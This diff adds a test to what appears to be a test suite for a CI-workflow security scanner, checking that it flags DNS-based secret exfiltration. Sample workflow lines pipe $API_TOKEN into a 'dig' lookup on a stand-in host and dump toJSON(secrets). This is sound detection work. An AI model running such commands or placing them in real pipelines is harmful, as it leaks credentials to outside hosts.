@@ -246,3 +246,9 @@ test('0.5.29 >| file and >& file hide an encoded secret from the log', () => {
 test('0.5.29 a quoted # inside ${{ }} does not hide toJSON(secrets)', () => {
   assert.ok(ci("run: echo '${{ format('#{0}', toJSON(secrets)) }}'\n", '.github/workflows/x.yml').forbidden.includes('secrets_dump'));
 });
+
+test('0.5.29 a DNS command after & runs; &dig= in a URL query does not', () => {
+  assert.ok(ci('run: sleep 1 &dig $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+  assert.ok(ci('run: sleep 1 & dig $API_TOKEN.x.example\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+  assert.ok(!ci('run: curl "https://x.example/q?a=1&dig=1" -H "Authorization: $API_TOKEN"\n', '.github/workflows/x.yml').forbidden.includes('dns_exfiltration'));
+});
